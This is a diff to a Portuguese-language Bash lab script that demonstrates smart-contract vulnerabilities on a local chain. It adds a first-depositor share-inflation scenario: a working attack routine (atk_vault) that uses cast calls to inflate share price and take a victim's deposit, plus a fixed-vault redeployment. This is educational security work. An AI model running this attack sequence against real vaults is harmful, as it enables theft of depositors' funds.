@@ -112,16 +112,19 @@ init_targets() {
   TARGET[treasury]="$(addr UnprotectedTreasury)"
   TARGET[flash]="$(addr LendingPoolVulnerable)"
   TARGET[overflow]="$(addr UncheckedBatchToken)"
+  TARGET[vault]=""  # idem: token + vault criados por quem prepara a vitima
+  VTOKEN=""
   TARGET[replay]="" # idem: o cofre e implantado por quem prepara a vitima
   TARGET[proxy]=""  # sem alvo fixo: o proxy e implantado por quem prepara a vitima (opcao 1)
-  local k; for k in reentrancy txorigin treasury flash overflow proxy replay; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
+  local k; for k in reentrancy txorigin treasury flash overflow proxy replay vault; do VICTIM[$k]="$OWNER"; KIND[$k]=vulneravel; done
 }
 
 # --- 1) Preparar vitima --------------------------------------------------------
 prepare() {
   local k="$1" w x v t l
   pick_wallet || return 0; w="$PICKED"
-  ask_eth || return 0; x="$ASKED"; v="$(cast to-wei "$x")"
+  if [ "$k" = vault ]; then x=0; v=0  # o deposito do vault e em tokens (mint aberto), nao em ETH
+  else ask_eth || return 0; x="$ASKED"; v="$(cast to-wei "$x")"; fi
   case "$k" in
     reentrancy)
       t="$(deploy src/vulnerable/ReentrancyVault.sol:ReentrancyVault "$w" 0)" || return 0
@@ -130,12 +133,16 @@ prepare() {
     treasury) t="$(deploy src/vulnerable/UnprotectedTreasury.sol:UnprotectedTreasury "$w" "$v")" || return 0 ;;
     replay) # o dev implanta o cofre com fundos; o signer (conta #6) autoriza os saques por assinatura
       t="$(deploy src/vulnerable/SignatureReplayVault.sol:SignatureReplayVault "$w" "$v" "$(account_addr 6)")" || return 0 ;;
+    vault) # token + vault vulneravel; a wallet escolhida sera a vitima (depositante)
+      VTOKEN="$(deploy src/mocks/MockERC20.sol:MockERC20 "$w" 0 "Token do cofre" TKN)" || return 0
+      t="$(deploy src/protocol/MiniVault.sol:MiniVaultVulnerable "$w" 0 "$VTOKEN")" || return 0 ;;
     proxy) # deploy do dev: logica + proxy com fundos; initialize() ainda NAO chamado (a janela do ataque)
       l="$(deploy src/vulnerable/UninitializedProxy.sol:VaultLogic "$w" 0)" || return 0
       t="$(deploy src/vulnerable/UninitializedProxy.sol:VaultProxy "$w" "$v" "$l")" || return 0 ;;
   esac
   TARGET[$k]="$t"; VICTIM[$k]="$w"; KIND[$k]=vulneravel
-  echo "  Vitima pronta: contrato $t com $x ETH de $w (saldo da wallet agora: $(eth "$w"))"
+  if [ "$k" = vault ]; then echo "  Vault pronto: $t (token $VTOKEN). A wallet $w sera a vitima (depositante)."
+  else echo "  Vitima pronta: contrato $t com $x ETH de $w (saldo da wallet agora: $(eth "$w"))"; fi
 }
 
 # Marca o evento no painel (./lab/dashboard.sh), se estiver rodando. Falha em silencio.
@@ -246,6 +253,32 @@ atk_replay() {
   echo "  Cofre DEPOIS: $(eth "$t") | atacante: $(eth "$ATTACKER")"
 }
 
+# tkn <conta>: saldo do token do vault, em unidades inteiras (2 casas)
+tkn() { printf '%.2f' "$(cast format-units "$(cast call "$VTOKEN" 'balanceOf(address)(uint256)' "$1" --rpc-url "$RPC_URL" | awk '{print $1}')" 18)"; }
+
+atk_vault() {
+  mark critica "Ataque: inflacao do 1o depositor" "iniciado pelo demo.sh"
+  local t="${TARGET[vault]}" v="${VICTIM[vault]}" d shares eve0
+  [ -n "$t" ] || { echo "  Sem vault: use 1) Preparar vitima (a wallet escolhida implanta token + vault)."; return 0; }
+  d="$(cast to-wei 10000)"
+  echo "  Alvo (${KIND[vault]}): $t | vitima (depositante): $v | Eve = atacante ($ATTACKER)"
+  # a Eve (atacante) comeca com 10.000 TKN + 1 unidade; a vitima com 10.000 TKN (mint do token e aberto no lab)
+  send "$ATTACKER_KEY" "$VTOKEN" 'mint(address,uint256)' "$ATTACKER" "$d" >/dev/null; send "$ATTACKER_KEY" "$VTOKEN" 'mint(address,uint256)' "$ATTACKER" 1 >/dev/null
+  send "$v" "$VTOKEN" 'mint(address,uint256)' "$v" "$d" >/dev/null
+  send "$ATTACKER_KEY" "$VTOKEN" 'approve(address,uint256)' "$t" "$(cast max-uint)" >/dev/null
+  eve0="$(tkn "$ATTACKER")"; echo "  Eve ANTES: $eve0 TKN | vitima: $(tkn "$v") TKN"
+  echo "  1) Eve deposita 1 unidade (1 cota):"; send "$ATTACKER_KEY" "$t" 'deposit(uint256,address)' 1 "$ATTACKER" || true
+  echo "  2) Eve DOA 10.000 TKN direto ao vault (transfer, sem deposit): cada cota passa a valer ~10.000 TKN"
+  send "$ATTACKER_KEY" "$VTOKEN" 'transfer(address,uint256)' "$t" "$d" || true
+  echo "  3) A vitima deposita 10.000 TKN:"
+  send "$v" "$VTOKEN" 'approve(address,uint256)' "$t" "$d" >/dev/null; send "$v" "$t" 'deposit(uint256,address)' "$d" "$v" || true
+  shares="$(cast call "$t" 'balanceOf(address)(uint256)' "$v" --rpc-url "$RPC_URL" | awk '{print $1}')"
+  echo "     cotas da vitima: $shares (vulneravel: 0 = o deposito virou da Eve; corrigido: > 0)"
+  echo "  4) Eve resgata a cota dela:"
+  send "$ATTACKER_KEY" "$t" 'redeem(uint256,address,address)' "$(cast call "$t" 'balanceOf(address)(uint256)' "$ATTACKER" --rpc-url "$RPC_URL" | awk '{print $1}')" "$ATTACKER" "$ATTACKER" || true
+  echo "  Eve DEPOIS: $(tkn "$ATTACKER") TKN (antes: $eve0) | vitima: $(tkn "$v") TKN | vault: $(tkn "$t") TKN"
+}
+
 # --- 3) Corrigir: implantar a versao corrigida e migrar os fundos ---------------
 fix() {
   mark info "Correcao aplicada" "versao corrigida implantada pelo demo.sh"
@@ -272,6 +305,10 @@ fix() {
       if [ "$v" = 0 ] || ! send "$w" "$old" 'withdrawAll()'; then v=0; echo "     Nada recuperado (tarde demais?)."; fi
       echo "  2) Implanta a tesouraria corrigida (onlyOwner) com os fundos..."
       new="$(deploy src/fixed/UnprotectedTreasuryFixed.sol:UnprotectedTreasuryFixed "$w" "$v")" || return 0 ;;
+    vault)
+      [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
+      echo "  Nao ha fundos a migrar: a vitima ja perdeu o deposito no vault vulneravel. Implanta o vault corrigido (cotas virtuais + exige >= 1 cota) para o mesmo token."
+      new="$(deploy src/protocol/MiniVault.sol:MiniVaultFixed "$w" 0 "$VTOKEN")" || return 0 ;;
     replay)
       [ -n "$old" ] || { echo "  Nada para corrigir: prepare a vitima primeiro (opcao 1)."; return 0; }
       v="$(cast balance "$old" --rpc-url "$RPC_URL")"
@@ -351,6 +388,7 @@ while true; do
  5) Overflow em unchecked  (tokens criados do nada)
  6) Proxy nao inicializado (initialize() aberto)
  7) Replay de assinatura  (mesma assinatura, varios saques)
+ 8) Inflacao do 1o depositor (vault de cotas)
  r) Restaurar estado inicial (reimplanta os contratos)
  s) Sair
 ---------------------------------------
@@ -364,6 +402,7 @@ EOF
     5) submenu overflow "OVERFLOW EM UNCHECKED" atk_overflow ;;
     6) submenu proxy "PROXY NAO INICIALIZADO" atk_proxy ;;
     7) submenu replay "REPLAY DE ASSINATURA" atk_replay ;;
+    8) submenu vault "INFLACAO DO 1o DEPOSITANTE" atk_vault ;;
     r) restore ;;
     s) break ;;
     *) echo "Opcao invalida." ;;
